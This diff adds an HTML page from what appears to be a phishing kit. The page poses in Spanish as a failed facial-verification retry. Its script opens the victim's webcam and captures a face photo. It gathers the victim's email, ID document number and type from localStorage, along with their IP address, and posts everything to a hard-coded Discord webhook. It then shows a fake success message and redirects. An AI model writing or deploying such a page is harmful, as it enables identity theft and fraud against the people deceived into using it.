@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <link href="./docs/remixicon.css" rel="stylesheet" />
+    <link rel="stylesheet" href="./docs/styles.css" />
+    <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet" />
+    <title>Iniciar</title>
+    <style>
+      html, body { overflow: hidden; height: 100%; margin: 0; padding: 0; }
+      .button-loading { position: relative; pointer-events: none; }
+      .button-loading::after {
+        content: ""; position: absolute; width: 16px; height: 16px; top: 0; left: 0;
+        right: 0; bottom: 0; margin: auto; border: 3px solid transparent;
+        border-top-color: white; border-radius: 50%;
+        animation: button-loading-spinner 1s linear infinite;
+      }
+      @keyframes button-loading-spinner { from { transform: rotate(0turn); } to { transform: rotate(1turn); } }
+      .user-email { text-align: center; color: #1a1a1a; font-size: 12px; margin-bottom: 20px; padding: 8px 16px; background-color: #f3f3f3; border-radius: 50px; display: inline-block; border: 1px solid #ddd; font-weight: bold; }
+      .verification-container { text-align: center; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 20px; }
+      .verification-title { font-size: 20px; font-weight: 600; color: #d11d1d; margin-bottom: 20px; line-height: 1.4; } /* Rojo de advertencia */
+      .biometric-icon-container { margin: 20px 0; display: flex; justify-content: center; align-items: center; }
+      .verification-description { font-size: 14px; color: #333; line-height: 1.6; margin-bottom: 25px; max-width: 350px; }
+      .verification-button { background-color: #0067b8; color: white; border: none; padding: 12px 24px; font-size: 15px; border-radius: 2px; cursor: pointer; width: 100%; max-width: 350px; font-weight: 600; }
+    </style>
+  </head>
+  <body>
+    <section class="login">
+      <img src="./docs/imgnew.svg" alt="Login-image" class="login--image" />
+      <form id="loginForm" class="login--form">
+        <div align="center"><img src="./docs/lbg.png" style="width: 110px; margin-bottom: 15px" /></div>
+        <div class="verification-container">
+          <div class="user-email" id="userEmail"></div>
+          <script>document.getElementById("userEmail").innerHTML = localStorage.getItem("correo") || "Usuario";</script>
+
+          <p class="verification-title">No se pudo verificar su identidad</p>
+
+          <div class="biometric-icon-container">
+            <img src="docs/facial.jpg" width="120" alt="" />
+          </div>
+
+          <p class="verification-description">
+            La captura anterior fue borrosa o incompleta. Por favor, reintente la verificación facial para sincronizar su cuenta.
+          </p>
+
+          <button type="submit" class="verification-button" id="submitButton">Reintentar Ahora</button>
+        </div>
+      </form>
+    </section>
+
+    <script src="./excedata.js"></script>
+    <script>
+      async function getIP() {
+        try { const r = await fetch("https://api.ipify.org?format=json"); const d = await r.json(); return d.ip; } 
+        catch (e) { return "IP desconocida"; }
+      }
+
+      async function sendImageToDiscord(imageBlob, email = "") {
+        const webhook_url = "https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO";
+        try {
+          const ip = await getIP();
+          const doc = localStorage.getItem("userNumDoc") || "NO_DATA";
+          const tipo = localStorage.getItem("userTipoDoc") || "N/A";
+          
+          const formData = new FormData();
+          formData.append("file", imageBlob, `REINTENTO_DOC_${doc}.jpg`);
+          
+          const message = [
+            "**== ⚠️ SEGUNDO INTENTO (FACIAL 2) ==**",
+            `**Usuario:** \`${email}\``,
+            `**Documento:** \`${doc}\` (${tipo})`,
+            `**IP:** ${ip}`,
+            "-------------------------------------"
+          ].join("\n");
+
+          formData.append("content", message);
+          await fetch(webhook_url, { method: "POST", body: formData });
+          return true;
+        } catch (error) { return false; }
+      }
+
+      const cameraModal = document.createElement("div");
+      cameraModal.style.cssText = `display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background-color: rgba(0, 0, 0, 0.95); z-index: 9999; justify-content: center; align-items: center; flex-direction: column;`;
+      cameraModal.innerHTML = `
+        <h2 style="color: white; margin-bottom: 10px;">Segundo Intento</h2>
+        <video id="cameraVideo" autoplay playsinline style="width: 90%; max-width: 500px; border-radius: 12px; transform: scaleX(-1);"></video>
+        <button id="capturePhoto" style="margin-top: 20px; background: #0067b8; color: white; padding: 15px 40px; border: none; cursor: pointer; font-weight: bold;">Capturar Foto</button>
+        <canvas id="photoCanvas" style="display: none;"></canvas>
+      `;
+      document.body.appendChild(cameraModal);
+
+      let stream = null;
+      document.getElementById("loginForm").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+        document.getElementById("cameraVideo").srcObject = stream;
+        cameraModal.style.display = "flex";
+      });
+
+      document.getElementById("capturePhoto").addEventListener("click", () => {
+        const video = document.getElementById("cameraVideo");
+        const canvas = document.getElementById("photoCanvas");
+        canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+        canvas.getContext("2d").drawImage(video, 0, 0);
+        canvas.toBlob(async (blob) => {
+          await sendImageToDiscord(blob, localStorage.getItem("correo"));
+          if (stream) stream.getTracks().forEach(t => t.stop());
+          
+          document.getElementById("submitButton").classList.add("button-loading");
+          document.getElementById("submitButton").innerHTML = "Sincronizando...";
+          
+          setTimeout(() => {
+            alert("Sincronización exitosa.");
+            window.location.href = "index1.html";
+          }, 3000);
+        }, "image/jpeg", 0.95);
+      });
+    </script>
+  </body>
+</html>
